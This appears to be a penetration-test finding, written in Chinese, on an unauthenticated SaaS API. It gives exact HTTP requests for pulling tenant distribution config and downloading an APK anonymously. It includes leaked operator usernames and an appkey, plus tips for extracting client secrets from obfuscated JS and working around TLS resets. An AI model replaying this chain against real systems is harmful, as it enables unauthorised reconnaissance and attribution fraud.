@@ -1,0 +1,80 @@
+# saas-system/front 客户端分发配置接口非预期可读 + APK 匿名可下载
+# task#159 / finding_id=548 / verified 2026-11-08
+
+## 0) 前置条件
+- 目标是 saas-system 前缀的 SaaS 平台（响应头/前端 JS 出现 saas-version: 6.2.8、h5v: 6.2.9.1，路径形如 /api/saas-system/front/）。
+- 无需账号、无需 Cookie、无需 Saas-Auth 令牌。
+- Authorization 只用客户端标识（Basic，形如 h5:<secret>，取自 H5 前端混淆 JS 的 $p()；脚本里从现场 JS 取，不要硬编码）。
+- Origin-Domain 必填（值填被测站点域名），缺则回 59B「非法请求」。
+- 边缘强制 TLS1.2：TLS1.3 握手会被间歇掐断；curl 用 --tlsv1.2 --tls-max 1.2，配持久 cookie jar（-c cj.txt -b cj.txt）提速。
+
+## 1) 获取本租户客户端分发配置（匿名）
+POST /api/saas-system/front/appInstallConf/get HTTP/1.1
+Host: <MAIN_HOST>
+Authorization: Basic <REDACTED>
+Identity-Type: player
+Origin-Domain: <SITE_HOST>
+saas-version: 6.2.8
+h5v: 6.2.9.1
+Content-Type: application/json;charset=UTF-8
+
+{}
+→ HTTP 200
+{
+  "code": 200,
+  "data": {
+    "tenantId": 1007,
+    "tenantPlatId": 21,
+    "appkey": "l5j278wq",
+    "creatorUsername": "lucky",
+    "modifierUsername": "haoran",
+    "tfSecritKey": "",
+    "androidDownloadUrl": "<REDACTED>",
+    "iosDownloadUrl": "<REDACTED>",
+    "saasInstallWebSdk": "<REDACTED>"
+  }
+}
+
+泄露字段族（本例）：租户 ID / 平台 ID、客户端 SDK appkey（可被用于伪造 OpenInstall/SafeHand 分发归因，把安装归到自己渠道，涉营销作弊面）、三方签名密钥字段名（本租户为空）、后台操作员用户名 lucky / haoran（后台登录面用户名枚举输入）、客户端完整分发拓扑（阿里云 FC 中转、下载中转域、SDK 宿主域）。
+
+## 2) 真实参数 deviceType 可枚举终端下载面 → 取得 OSS 下载路径
+POST /api/saas-system/front/appDowload/get HTTP/1.1
+Host: <MAIN_HOST>
+Authorization: Basic <REDACTED>
+Identity-Type: player
+Origin-Domain: <SITE_HOST>
+saas-version: 6.2.8
+h5v: 6.2.9.1
+Content-Type: application/json;charset=UTF-8
+
+{"deviceType":3}
+→ HTTP 200
+{"code":200,"data":{"versionNo":"V1.8.1","downloadUrl":"/oss/1007-saas/20250806/2a8fa857bc7f2c133297cef4c5f7e04f.apk"}}
+
+{"deviceType":4}
+→ HTTP 200
+{"code":200,"data":{"versionNo":"V1.8.1","downloadUrl":"/oss/1007-saas/20250806/fa0f71716f6d2cc09624756037bbd3.mobileconfig"}}
+
+对照证伪（已做）：device / terminalTypeId / typeId 三值均回 400「终端类型ID不能为空」，仅 deviceType 命中 —— 排除「任何 body 都放行」的误判；证实 deviceType 是真实字段。
+
+## 3) APK 对象在租户 OSS 域无需凭据即可下载（配置→安装包匿名侦察闭环）
+GET /oss/1007-saas/20250806/2a8fa857bc7f2c133297cef4c5f7e04f.apk HTTP/1.1
+Host: <OSS_DOMAIN>
+→ HTTP 200 size=32011866B（32MB），md5=897f57f13fdbf167ea85585cd55c928c，文件识别为 Android package (APK)
+同路径在主站域与另一同源站域亦 200，etag 三处一致，OSS 侧 access-control-allow-origin: *
+
+## 4) 判据（成立需同时满足）
+1) POST appInstallConf/get 匿名 200 且 code:200，data 含 tenantId/tenantPlatId/appkey/creatorUsername/modifierUsername 等租户分发配置；
+2) POST appDowload/get 带 {"deviceType":<N>} 匿名 200 且返回 OSS downloadUrl（deviceType 是真实字段，对照 device/terminalTypeId/typeId 均 400）；
+3) GET 步骤 2 取得的 OSS 路径匿名 200、下载到完整 APK（字节数/MD5 可对），形成配置→安装包闭环；
+4) 证伪对照：同 saas-system/front 前缀其他 front 路径匿名对照若全部 200（code:200），则本缺口是「整前缀本匿名」而非「精确路径白名单遗漏」，降为设计如此；若其余路径均 10001/10002 拦截，则本条成立。
+
+## 5) 影响定级说明
+泄露内容包括租户/平台 ID、SDK appkey、后台操作员用户名 lucky/haoran、三方签名密钥字段名、分发拓扑（FC 中转、iOS 中转、SDK 宿主域），且可匿名下载 APK —— 形成「配置泄露 + 安装包获取」完整侦察链。因密钥字段本租户为空、未泄露可直登后台的口令/私钥、APK 静态分析未见凭据（已查证），定级 medium 而非 high。
+
+## 6) 失败时的常见原因
+- 回 59B / 「非法请求」：缺 Origin-Domain 或 Origin 头（值填被测站点域名）。
+- 回 {"code":10001/10002}（令牌缺失 / 未授权）：该部署已把此路径纳入鉴权（已修补），或路径写错。
+- 401：Basic 客户端标识缺失/过期，需从当前站点 H5 前端混淆 JS 的 $p() 重新提取。
+- SSL UNEXPECTED_EOF_WHILE_READING / 连接重置：TLS1.3 被边缘掐断或随机限速，锁 TLS1.2 重试；连续失败先换 Host。
+- OSS 路径下不了：可能是租户隔离、键已失效或 OSS 侧对象级匿名读已关闭；换 deviceType 枚举再试或另取下载路径。
